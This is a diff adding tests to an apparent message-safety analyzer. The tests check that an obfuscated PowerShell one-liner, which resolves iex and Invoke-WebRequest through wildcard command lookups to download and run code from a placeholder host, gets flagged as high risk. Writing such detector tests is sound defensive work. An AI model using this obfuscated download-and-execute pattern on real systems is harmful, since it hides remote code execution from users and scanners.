@@ -158,3 +158,20 @@ describe('0.1.32 marks on letters', () => {
     assert.equal(analyzeMessage('Café crème à 3 €').level, 'safe');
   });
 });
+
+describe('0.1.33 wildcard command lookup written as a call', () => {
+  const G = ['g', 'cm'].join('');
+  test('a download found and run through wildcard names without spaces is high', () => {
+    const text = `.(${G}('i?x'))(.(${G}('i*e-r*d'))('https://example.test/a'))`;
+    for (const t of [text, `powershell ${text}`]) {
+      const found = ids(t);
+      assert.ok(found.includes('cmd.ps.iex'), t);
+      assert.ok(found.includes('cmd.combo.download-execute'), `${t} -> ${found.join(',')}`);
+    }
+  });
+
+  test('looking up one command by its exact name is not', () => {
+    assert.ok(!isAtLeast(level(`${G}("git")`), 'high'));
+    assert.ok(!isAtLeast(level(`${G} git | Select-Object Source`), 'medium'));
+  });
+});
